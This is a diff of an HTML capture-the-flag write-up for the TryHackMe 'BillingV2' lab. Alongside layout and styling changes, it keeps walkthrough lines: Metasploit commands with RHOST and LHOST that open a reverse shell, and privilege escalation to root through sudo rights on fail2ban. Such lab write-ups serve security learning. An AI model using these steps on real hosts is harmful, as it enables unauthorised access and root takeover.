@@ -1,86 +1,23 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <title>⌈ CTF – Challenge Name ⌋</title>
-  <link rel="icon" href="/favicon_64px.png">
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-    }
-
-    html, body {
-      background-color: #0e0e0e;
-      color: #e0e0e0;
-      font-family: monospace;
-      line-height: 1.6;
-      padding: 40px;
-    }
-
-    h1, h2, h3 {
-      color: #ff5c5c;
-      margin-bottom: 10px;
-    }
-
-    a {
-      color: #7fc7ff;
-      text-decoration: none;
-    }
-
-    a:hover {
-      text-shadow: 0 0 4px #7fc7ff;
-    }
-
-    code, pre {
-      background: #1a1a1a;
-      padding: 10px;
-      border-radius: 5px;
-      display: block;
-      margin: 10px 0;
-      color: #9aff9a;
-      overflow-x: auto;
-    }
-
-
-
-    .container {
-      max-width: 900px;
-      margin: 0 auto;
-    }
-
-    .back-btn {
-      margin-top: 40px;
-      display: inline-block;
-      padding: 10px 20px;
-      border: 2px solid #ccc;
-      color: #ccc;
-      text-decoration: none;
-    }
-
-    .back-btn:hover {
-      background-color: #ff5c5c;
-      color: #111;
-    }
-
-    .meta {
-      color: #888;
-      font-size: 0.9rem;
-      margin-bottom: 20px;
-    }
-
-    hr {
-      border: none;
-      border-top: 1px solid #333;
-      margin: 30px 0;
-    }
-  </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>BillingV2 · Wakura</title>
+<link rel="icon" href="signal.svg">
+<link rel="stylesheet" href="wired.css">
 </head>
 <body>
-  <div class="container">
-    <h1>⌈ CTF Writeup – BillingV2 - easy linux - tryhackme⌋</h1>
-    <div class="meta">Category: Web | Points: 50 | Date: 2025-04-15</div>
+<header>
+<a class="brand" href="index.html"><span>⟢</span> wakura / wired</a>
+<nav><a href="ctf-list.html">Writeups</a>
+<a href="about.html">About</a>
+<a href="hardware.html">Hardware</a>
+<a href="dir.html">/etc</a>
+<a href="login.html">Wired Login</a></nav>
+</header>
+<main class="">
+<small>TryHackMe / Easy Linux</small><h1>BillingV2</h1><div class="meta">Category: Web | Points: 50 | Date: 2025-04-15</div>
 
     <h2>🧠 Description</h2>
     <p>
@@ -100,7 +37,7 @@ PORT     STATE SERVICE VERSION
 3306/tcp open  mysql   MariaDB 10.3.23 or earlier (unauthorized)
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
     </pre>
-    </p>
+<p>
     as you can see port 80 (http) is open so let's see
     </p>
     <pre>
@@ -114,16 +51,16 @@ msf > set RHOST 10.10.153.83
 msf > set LHOST 10.21.165.46
 msf > exploit
 
-<img src="ctf1.png" alt="metasploit-ctf1" width="600">
+<img loading="lazy" src="ctf1.png" alt="metasploit-ctf1" width="600">
 and we have a reverse shell.
     </pre>
     <h2>🔓 Flag and privilege escalation</h2>
     <pre>
 we now have the user flag
-<img src="ctf12.png" alt="user-flag" width="600">   
+<img loading="lazy" src="ctf12.png" alt="user-flag" width="600">   
 now for the root flag we need to find a way to become root
 lets do a sudo -l
-<img src="ctf123.png" alt="sudo-l" width="600"> 
+<img loading="lazy" src="ctf123.png" alt="sudo-l" width="600"> 
 so we can exploit fail2ban because we have sudo rights on it.
 By searching we can find that it is indeed possible to mount root thanks to fail2ban.
     </pre>
@@ -147,7 +84,7 @@ sudo fail2ban-client set sshd banip 1.2.3.5
 
 And we are root.
     
-<img src="ctf1234.png" alt="sudo-l" width="600"> 
+<img loading="lazy" src="ctf1234.png" alt="sudo-l" width="600"> 
     </pre>
     
 
@@ -158,6 +95,8 @@ And we are root.
 
     <hr>
     <a href="ctf-list.html" class="back-btn">← Back to CTF List</a>
-  </div>
+  
+</main>
+<footer><a href="make%20me%20sad.html">[ The Void ]</a><a href="help.html">Help</a><a href="mailto:wakura@protonmail.com">wakura@protonmail.com</a><small>© A.Wakura</small></footer>
 </body>
 </html>
